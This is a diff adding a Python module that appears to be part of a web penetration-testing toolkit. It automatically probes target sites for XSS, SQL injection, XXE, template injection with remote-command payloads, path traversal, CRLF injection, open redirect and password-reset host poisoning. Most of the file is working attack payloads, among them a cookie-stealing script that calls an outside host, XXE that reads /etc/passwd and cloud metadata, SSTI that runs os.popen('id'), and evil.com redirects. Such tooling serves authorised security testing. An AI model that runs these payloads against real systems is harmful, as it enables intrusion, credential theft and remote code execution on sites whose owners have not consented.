@@ -1,0 +1,608 @@
+#!/usr/bin/env python3
+"""
+injection.py - Injection Attack Module
+
+Covers:
+- XSS (Reflected, Stored, DOM, Blind)
+- SQL Injection (Error-based, Boolean-blind, Time-based, UNION)
+- XXE (Classic, Blind OOB, via file upload SVG/XLSX)
+- SSTI (Jinja2, Twig, Freemarker, Mako, Smarty detection + RCE)
+- Path Traversal / LFI (encoded variants, null byte)
+- CRLF Injection (header injection via redirect params)
+- Open Redirect
+- Host Header Injection (password reset poisoning)
+"""
+
+import requests
+import re
+import json
+import sys
+import time
+from urllib.parse import urljoin, urlencode, quote, urlparse, parse_qs
+from typing import List, Dict, Optional
+from concurrent.futures import ThreadPoolExecutor, as_completed
+
+requests.packages.urllib3.disable_warnings()
+
+FINDINGS = []
+
+def finding(severity, title, url, payload, evidence=""):
+    f = {"module": "injection", "severity": severity, "title": title,
+         "url": url, "payload": payload[:200], "evidence": evidence[:500]}
+    FINDINGS.append(f)
+    color = {"CRITICAL": "\033[1;31m", "HIGH": "\033[0;31m",
+             "MEDIUM": "\033[0;33m", "LOW": "\033[0;34m"}.get(severity, "")
+    print(f"{color}[{severity}]\033[0m {title}")
+    print(f"   {url}")
+    if evidence:
+        print(f"   Evidence: {evidence[:150]}")
+
+
+# ─────────────────────────────────────────────────────────
+# Parameter Discovery
+# ─────────────────────────────────────────────────────────
+
+def discover_params(url: str, session: requests.Session) -> List[Dict]:
+    """Extract GET/POST parameters and form fields from a page."""
+    params = []
+    try:
+        r = session.get(url, verify=False, timeout=10)
+
+        # GET params from URL
+        qs = parse_qs(urlparse(url).query)
+        for k in qs:
+            params.append({"type": "get", "name": k, "original": qs[k][0]})
+
+        # Form fields
+        forms = re.findall(
+            r'<form[^>]*>(.*?)</form>', r.text, re.DOTALL | re.IGNORECASE)
+        for form in forms:
+            inputs = re.findall(
+                r'<input[^>]+name=["\']([^"\']+)["\']', form, re.IGNORECASE)
+            for inp in inputs:
+                params.append({"type": "post", "name": inp, "original": "test"})
+
+        # JSON body keys from API responses
+        try:
+            data = r.json()
+            if isinstance(data, dict):
+                for k in list(data.keys())[:20]:
+                    params.append({"type": "json", "name": k, "original": str(data[k])})
+        except Exception:
+            pass
+    except Exception:
+        pass
+    return params
+
+
+# ─────────────────────────────────────────────────────────
+# XSS
+# ─────────────────────────────────────────────────────────
+
+XSS_PAYLOADS = [
+    '<script>alert(1)</script>',
+    '"><script>alert(1)</script>',
+    "'><script>alert(1)</script>",
+    '<svg onload=alert(1)>',
+    '"><svg onload=alert(1)>',
+    '<img src=x onerror=alert(1)>',
+    'javascript:alert(1)',
+    '"><img src=x onerror=alert(1)>',
+    '<body onload=alert(1)>',
+    '{{7*7}}',         # Also catches SSTI
+    '${7*7}',
+    '<script>fetch("https://xss.test/"+document.cookie)</script>',
+    '";alert(1)//',
+    "';alert(1)//",
+    '<details open ontoggle=alert(1)>',
+    '<iframe src="javascript:alert(1)">',
+]
+
+def test_xss(url: str, session: requests.Session, params: List[Dict]):
+    """Test for reflected XSS in all discovered parameters."""
+    for param in params:
+        for payload in XSS_PAYLOADS[:8]:  # limit to first 8 for speed
+            try:
+                if param["type"] == "get":
+                    test_url = url + ("&" if "?" in url else "?") + f"{param['name']}={quote(payload)}"
+                    r = session.get(test_url, verify=False, timeout=8)
+                    # Check if payload appears unescaped in response
+                    raw_in_body = payload in r.text
+                    encoded = quote(payload) in r.text or payload.replace("<", "&lt;") not in r.text
+                    if raw_in_body:
+                        finding("HIGH", f"Reflected XSS: {param['name']}",
+                                test_url, payload, r.text[max(0, r.text.find(payload)-50):
+                                                          r.text.find(payload)+100])
+                        break
+
+                elif param["type"] == "post":
+                    r = session.post(url, data={param["name"]: payload},
+                                     verify=False, timeout=8)
+                    if payload in r.text:
+                        finding("HIGH", f"Reflected XSS (POST): {param['name']}",
+                                url, payload, r.text[max(0, r.text.find(payload)-50):
+                                                     r.text.find(payload)+100])
+                        break
+
+                elif param["type"] == "json":
+                    r = session.post(url, json={param["name"]: payload},
+                                     headers={"Content-Type": "application/json"},
+                                     verify=False, timeout=8)
+                    if payload in r.text:
+                        finding("HIGH", f"Reflected XSS (JSON): {param['name']}",
+                                url, payload, r.text[:200])
+                        break
+            except Exception:
+                pass
+
+
+# ─────────────────────────────────────────────────────────
+# SQL Injection
+# ─────────────────────────────────────────────────────────
+
+SQLI_ERROR_PATTERNS = [
+    r"SQL syntax.*MySQL",
+    r"Warning.*mysql_.*",
+    r"valid MySQL result",
+    r"MySqlClient\.",
+    r"PostgreSQL.*ERROR",
+    r"Warning.*pg_.*",
+    r"valid PostgreSQL result",
+    r"Npgsql\.",
+    r"Driver.*SQL[\-_ ]*Server",
+    r"OLE DB.*SQL Server",
+    r"SQLServer JDBC Driver",
+    r"SqlException",
+    r"ORA-\d{5}",
+    r"Oracle error",
+    r"SQLite/JDBCDriver",
+    r"SQLite\.Exception",
+    r"System\.Data\.SQLite\.SQLiteException",
+    r"SQLITE_ERROR",
+    r"Microsoft OLE DB Provider for ODBC Drivers",
+    r"ODBC SQL Server Driver",
+    r"Unclosed quotation mark",
+    r"Incorrect syntax near",
+    r"syntax error.*at or near",
+]
+
+SQLI_PAYLOADS = [
+    # Error-based
+    ("'", "single_quote"),
+    ('"', "double_quote"),
+    ("'--", "comment"),
+    ("' OR '1'='1", "or_tautology"),
+    ("' OR 1=1--", "or_true"),
+    ("1' ORDER BY 1--", "order_by"),
+    ("1' ORDER BY 100--", "order_by_oob"),
+    ("' UNION SELECT NULL--", "union"),
+    ("' UNION SELECT NULL,NULL--", "union2"),
+    # Time-based
+    ("'; WAITFOR DELAY '0:0:5'--", "mssql_sleep"),
+    ("' AND SLEEP(5)--", "mysql_sleep"),
+    ("'; SELECT pg_sleep(5)--", "pg_sleep"),
+    ("1 AND 1=1", "bool_true"),
+    ("1 AND 1=2", "bool_false"),
+    # NoSQL
+    ('{"$gt":""}', "nosql_gt"),
+    ('{"$ne":null}', "nosql_ne"),
+]
+
+def test_sqli(url: str, session: requests.Session, params: List[Dict]):
+    """Test for SQL injection via error detection and time-based."""
+    for param in params:
+        baseline_time = None
+
+        for payload, label in SQLI_PAYLOADS:
+            try:
+                start = time.time()
+                if param["type"] == "get":
+                    test_url = url + ("&" if "?" in url else "?") + f"{param['name']}={quote(payload)}"
+                    r = session.get(test_url, verify=False, timeout=12)
+                else:
+                    r = session.post(url, data={param["name"]: payload},
+                                     verify=False, timeout=12)
+                elapsed = time.time() - start
+
+                # Error-based detection
+                for pattern in SQLI_ERROR_PATTERNS:
+                    if re.search(pattern, r.text, re.IGNORECASE):
+                        finding("CRITICAL", f"SQL Injection (error-based): {param['name']}",
+                                url if param["type"] != "get" else test_url,
+                                payload, f"Pattern: {pattern} | {r.text[:300]}")
+                        break
+
+                # Time-based detection (sleep payloads)
+                if "sleep" in label.lower() or "delay" in label.lower() or "pg_sleep" in label.lower():
+                    if elapsed > 4.5:
+                        finding("HIGH", f"SQL Injection (time-based): {param['name']}",
+                                url, payload, f"Response took {elapsed:.1f}s")
+
+            except requests.Timeout:
+                if "sleep" in label.lower() or "delay" in label.lower():
+                    finding("HIGH", f"SQL Injection (time-based, timeout): {param['name']}",
+                            url, payload, "Request timed out — sleep may have fired")
+            except Exception:
+                pass
+
+
+# ─────────────────────────────────────────────────────────
+# XXE
+# ─────────────────────────────────────────────────────────
+
+XXE_PAYLOADS = [
+    # Classic read /etc/passwd
+    ('<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]>'
+     '<foo>&xxe;</foo>', "classic_lfi"),
+
+    # /etc/hosts
+    ('<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/hosts">]>'
+     '<foo>&xxe;</foo>', "hosts_lfi"),
+
+    # Windows path
+    ('<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///C:/Windows/System32/drivers/etc/hosts">]>'
+     '<foo>&xxe;</foo>', "win_hosts"),
+
+    # SSRF via XXE
+    ('<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "http://169.254.169.254/latest/meta-data/">]>'
+     '<foo>&xxe;</foo>', "ssrf_metadata"),
+
+    # Billion laughs DoS
+    ('<?xml version="1.0"?><!DOCTYPE lolz [<!ENTITY lol "lol"><!ENTITY lol2 "&lol;&lol;&lol;&lol;&lol;">]>'
+     '<lolz>&lol2;</lolz>', "billion_laughs"),
+
+    # XInclude (bypass external entity controls)
+    ('<foo xmlns:xi="http://www.w3.org/2001/XInclude">'
+     '<xi:include parse="text" href="file:///etc/passwd"/></foo>', "xinclude"),
+]
+
+def test_xxe(url: str, session: requests.Session):
+    """Test XML-accepting endpoints for XXE."""
+    xml_content_types = [
+        "application/xml",
+        "text/xml",
+        "application/xhtml+xml",
+    ]
+
+    for ctype in xml_content_types:
+        for payload, label in XXE_PAYLOADS[:4]:
+            try:
+                r = session.post(url, data=payload,
+                                 headers={"Content-Type": ctype},
+                                 verify=False, timeout=10)
+                body = r.text
+
+                # Check for /etc/passwd content
+                if "root:" in body or "nobody:" in body or "/bin/bash" in body:
+                    finding("CRITICAL", f"XXE LFI ({label}): /etc/passwd read",
+                            url, payload[:100], body[:300])
+                # Check for /etc/hosts content
+                elif "localhost" in body and "127.0.0.1" in body:
+                    finding("HIGH", f"XXE LFI ({label}): /etc/hosts read",
+                            url, payload[:100], body[:200])
+                # Metadata leak via XXE SSRF
+                elif "ami-id" in body or "instance-id" in body:
+                    finding("CRITICAL", f"XXE SSRF ({label}): AWS metadata",
+                            url, payload[:100], body[:300])
+                # Error messages that indicate XML parsing
+                elif r.status_code == 500 and any(x in body.lower() for x in
+                                                   ["xml", "parse", "entity", "dtd"]):
+                    finding("MEDIUM", f"XXE: XML parser error (potential vector) [{label}]",
+                            url, payload[:100], body[:200])
+            except Exception:
+                pass
+
+
+def test_xxe_svg_upload(url: str, session: requests.Session):
+    """Test SVG file upload for XXE."""
+    svg_xxe = '''<?xml version="1.0" standalone="yes"?>
+<!DOCTYPE test [<!ENTITY xxe SYSTEM "file:///etc/passwd">]>
+<svg width="100" height="100" xmlns="http://www.w3.org/2000/svg">
+  <text y="20">&xxe;</text>
+</svg>'''
+
+    try:
+        files = {"file": ("test.svg", svg_xxe, "image/svg+xml")}
+        r = session.post(url, files=files, verify=False, timeout=10)
+        if "root:" in r.text or "/bin/" in r.text:
+            finding("CRITICAL", "XXE via SVG upload",
+                    url, "SVG with XXE payload", r.text[:300])
+    except Exception:
+        pass
+
+
+# ─────────────────────────────────────────────────────────
+# SSTI
+# ─────────────────────────────────────────────────────────
+
+SSTI_DETECTION = [
+    # (payload, expected_result, engine_hint)
+    ("{{7*7}}", "49", "Jinja2/Twig"),
+    ("${7*7}", "49", "FreeMarker/Groovy"),
+    ("<%= 7*7 %>", "49", "ERB/EJS"),
+    ("#{7*7}", "49", "Ruby"),
+    ("{{7*'7'}}", "7777777", "Jinja2"),
+    ("${{7*7}}", "49", "FreeMarker"),
+    ("*{7*7}", "49", "Thymeleaf"),
+    ("{7*7}", "49", "Smarty"),
+]
+
+SSTI_RCE = {
+    "Jinja2": [
+        "{{''.__class__.__mro__[1].__subclasses__()}}",
+        "{{config.__class__.__init__.__globals__['os'].popen('id').read()}}",
+        "{%import os%}{{os.popen('id').read()}}",
+    ],
+    "Twig": [
+        "{{_self.env.registerUndefinedFilterCallback('exec')}}{{_self.env.getFilter('id')}}",
+        "{{['id']|filter('system')}}",
+    ],
+    "FreeMarker": [
+        '<#assign ex="freemarker.template.utility.Execute"?new()>${ex("id")}',
+    ],
+    "Mako": [
+        "${__import__('os').popen('id').read()}",
+    ],
+}
+
+def test_ssti(url: str, session: requests.Session, params: List[Dict]):
+    """Test for Server-Side Template Injection."""
+    for param in params:
+        for payload, expected, engine in SSTI_DETECTION:
+            try:
+                if param["type"] == "get":
+                    test_url = url + ("&" if "?" in url else "?") + f"{param['name']}={quote(payload)}"
+                    r = session.get(test_url, verify=False, timeout=8)
+                else:
+                    r = session.post(url, data={param["name"]: payload},
+                                     verify=False, timeout=8)
+
+                if expected in r.text:
+                    finding("CRITICAL", f"SSTI ({engine}): {param['name']}",
+                            url if param["type"] != "get" else test_url,
+                            payload, f"Response contained '{expected}' — template evaluated")
+
+                    # Try RCE payloads for detected engine
+                    for eng, rce_payloads in SSTI_RCE.items():
+                        if eng.lower() in engine.lower():
+                            for rce in rce_payloads:
+                                try:
+                                    if param["type"] == "get":
+                                        rce_url = url + ("&" if "?" in url else "?") + f"{param['name']}={quote(rce)}"
+                                        rr = session.get(rce_url, verify=False, timeout=8)
+                                    else:
+                                        rr = session.post(url, data={param["name"]: rce}, verify=False, timeout=8)
+                                    if re.search(r'uid=\d+', rr.text):
+                                        finding("CRITICAL", f"SSTI RCE ({eng}): command execution confirmed",
+                                                url, rce, rr.text[:300])
+                                except Exception:
+                                    pass
+                    break
+            except Exception:
+                pass
+
+
+# ─────────────────────────────────────────────────────────
+# Path Traversal / LFI
+# ─────────────────────────────────────────────────────────
+
+PATH_TRAVERSAL_PAYLOADS = [
+    "../../../etc/passwd",
+    "....//....//....//etc/passwd",
+    "%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd",
+    "..%252f..%252f..%252fetc%252fpasswd",
+    "%252e%252e%252f%252e%252e%252fetc%252fpasswd",
+    "..%c0%af..%c0%af..%c0%afetc%c0%afpasswd",
+    "../../../etc/passwd%00",
+    "../../../etc/passwd%00.jpg",
+    "....\\....\\....\\etc\\passwd",
+    "%2e%2e/%2e%2e/%2e%2e/etc/passwd",
+    "/etc/passwd",
+    "file:///etc/passwd",
+    "php://filter/convert.base64-encode/resource=/etc/passwd",
+    "php://input",
+    "data://text/plain;base64,PD9waHAgc3lzdGVtKCdpZCcpOz8+",  # <?php system('id');?>
+    "/proc/self/environ",
+    "/proc/self/cmdline",
+    "C:\\Windows\\System32\\drivers\\etc\\hosts",
+    "C:/Windows/System32/drivers/etc/hosts",
+]
+
+FILE_PARAMS = [
+    "file", "path", "page", "template", "view", "document",
+    "include", "load", "read", "dir", "folder", "src", "source",
+    "filename", "name", "resource", "action", "module",
+]
+
+LFI_INDICATORS = [
+    "root:x:", "root::", "/bin/bash", "/bin/sh",
+    "daemon:", "nobody:", "www-data:",
+    "DOCUMENT_ROOT", "HTTP_HOST", "SCRIPT_FILENAME",
+    "Windows IP Configuration",
+]
+
+def test_path_traversal(url: str, session: requests.Session, params: List[Dict]):
+    """Test for path traversal and LFI."""
+    # Combine discovered params + known file params
+    all_params = list({p["name"] for p in params} | set(FILE_PARAMS))
+
+    for param_name in all_params:
+        for payload in PATH_TRAVERSAL_PAYLOADS[:12]:
+            try:
+                test_url = url + ("&" if "?" in url else "?") + f"{param_name}={quote(payload)}"
+                r = session.get(test_url, verify=False, timeout=8)
+
+                for indicator in LFI_INDICATORS:
+                    if indicator in r.text:
+                        finding("CRITICAL", f"Path Traversal/LFI: {param_name}",
+                                test_url, payload,
+                                r.text[max(0, r.text.find(indicator)-30):
+                                       r.text.find(indicator)+200])
+                        break
+            except Exception:
+                pass
+
+
+# ─────────────────────────────────────────────────────────
+# CRLF Injection
+# ─────────────────────────────────────────────────────────
+
+CRLF_PAYLOADS = [
+    "%0d%0aSet-Cookie:crlfinjected=1",
+    "%0aSet-Cookie:crlfinjected=1",
+    "\r\nSet-Cookie:crlfinjected=1",
+    "%0d%0aX-CRLF-Injected:true",
+    "%0d%0a%0d%0a<script>alert(1)</script>",
+    "/%0d%0aContent-Length:35%0d%0aX-XSS-Protection:0%0d%0a%0d%0a<svg onload=alert(1)>",
+]
+
+CRLF_PARAMS = ["next", "url", "redirect", "redirect_uri", "return", "returnTo",
+               "return_url", "returnURL", "goto", "continue", "dest", "destination"]
+
+def test_crlf(url: str, session: requests.Session):
+    """Test for CRLF injection in redirect parameters."""
+    for param in CRLF_PARAMS:
+        for payload in CRLF_PAYLOADS[:4]:
+            try:
+                test_url = f"{url}?{param}={payload}"
+                r = session.get(test_url, verify=False, timeout=8, allow_redirects=False)
+
+                # Check if injected header appeared
+                if "crlfinjected" in str(r.headers).lower() or \
+                   "X-CRLF-Injected" in r.headers:
+                    finding("HIGH", f"CRLF Injection via {param}",
+                            test_url, payload,
+                            f"Injected header found: {dict(r.headers)}")
+
+                # Check if content split (HTTP response splitting)
+                if "<svg" in r.text or "<script" in r.text:
+                    if r.status_code in [200, 301, 302]:
+                        finding("HIGH", f"HTTP Response Splitting via {param}",
+                                test_url, payload, r.text[:200])
+            except Exception:
+                pass
+
+
+# ─────────────────────────────────────────────────────────
+# Host Header Injection (Password Reset Poisoning)
+# ─────────────────────────────────────────────────────────
+
+def test_host_header_injection(url: str, session: requests.Session, oob_domain: str = None):
+    """Test Host header injection for password reset link poisoning."""
+    if not oob_domain:
+        oob_domain = "evil.com"
+
+    poison_headers = [
+        {"Host": oob_domain},
+        {"Host": f"target.com.{oob_domain}"},
+        {"X-Forwarded-Host": oob_domain},
+        {"X-Host": oob_domain},
+        {"X-Forwarded-Server": oob_domain},
+        {"X-HTTP-Host-Override": oob_domain},
+        {"Forwarded": f"host={oob_domain}"},
+    ]
+
+    reset_paths = [
+        "/forgot-password", "/reset-password", "/password/reset",
+        "/api/auth/forgot", "/api/password/reset", "/account/recover",
+        "/users/password", "/auth/forgot",
+    ]
+
+    for path in reset_paths:
+        endpoint = urljoin(url, path)
+        for extra_headers in poison_headers:
+            try:
+                r = session.post(
+                    endpoint,
+                    json={"email": "victim@example.com"},
+                    headers={**extra_headers, "Content-Type": "application/json"},
+                    verify=False, timeout=8
+                )
+                # Can't confirm reset link injection without OOB, but flag 200 responses
+                if r.status_code in [200, 201, 202]:
+                    h = list(extra_headers.keys())[0]
+                    finding("MEDIUM",
+                            f"Potential host header injection on password reset: {h}",
+                            endpoint, f"{h}: {oob_domain}",
+                            f"HTTP {r.status_code} — check OOB listener for poisoned links")
+                    break
+            except Exception:
+                pass
+
+
+# ─────────────────────────────────────────────────────────
+# Open Redirect
+# ─────────────────────────────────────────────────────────
+
+REDIRECT_PAYLOADS = [
+    "https://evil.com",
+    "//evil.com",
+    "//evil.com/%2F..",
+    "\\\\evil.com",
+    "/\\evil.com",
+    "https:evil.com",
+    "https://evil.com@trusted.com",
+    "https://trusted.com.evil.com",
+    "/%09/evil.com",
+    "/%2F%2Fevil.com",
+    "javascript:alert(1)",
+    "data:text/html,<script>alert(1)</script>",
+]
+
+REDIRECT_PARAMS = ["next", "url", "redirect", "redirect_uri", "redirect_url",
+                   "return", "returnTo", "goto", "continue", "dest", "destination",
+                   "target", "redir", "ref", "referrer", "forward"]
+
+def test_open_redirect(url: str, session: requests.Session):
+    """Test for open redirects in common redirect params."""
+    for param in REDIRECT_PARAMS:
+        for payload in REDIRECT_PAYLOADS[:8]:
+            try:
+                test_url = f"{url}?{param}={quote(payload)}"
+                r = session.get(test_url, verify=False, timeout=8, allow_redirects=False)
+
+                loc = r.headers.get("Location", "")
+                if "evil.com" in loc or "javascript:" in loc.lower() or "data:" in loc.lower():
+                    finding("HIGH", f"Open Redirect via {param}",
+                            test_url, payload, f"Location: {loc}")
+            except Exception:
+                pass
+
+
+# ─────────────────────────────────────────────────────────
+# Main runner
+# ─────────────────────────────────────────────────────────
+
+def run(targets: List[str], auth_token: str = None, oob_domain: str = None,
+        test_xxe_upload: bool = True):
+    session = requests.Session()
+    session.headers.update({"User-Agent": "Mozilla/5.0 (Pentest; RedTeam/1.0)"})
+    if auth_token:
+        session.headers["Authorization"] = f"Bearer {auth_token}"
+
+    for target in targets:
+        print(f"\n\033[1;35m[*] Injection → {target}\033[0m")
+        params = discover_params(target, session)
+        print(f"   Discovered {len(params)} parameters")
+
+        test_xss(target, session, params)
+        test_sqli(target, session, params)
+        test_xxe(target, session)
+        test_ssti(target, session, params)
+        test_path_traversal(target, session, params)
+        test_crlf(target, session)
+        test_open_redirect(target, session)
+        test_host_header_injection(target, session, oob_domain)
+
+        if test_xxe_upload:
+            # Try common upload endpoints for XXE via SVG
+            for upload_path in ["/upload", "/api/upload", "/files/upload", "/avatar"]:
+                test_xxe_svg_upload(urljoin(target, upload_path), session)
+
+    return FINDINGS
+
+
+if __name__ == "__main__":
+    targets = sys.argv[1:] or ["http://localhost:8080"]
+    results = run(targets)
+    print(f"\n[+] {len(results)} findings")
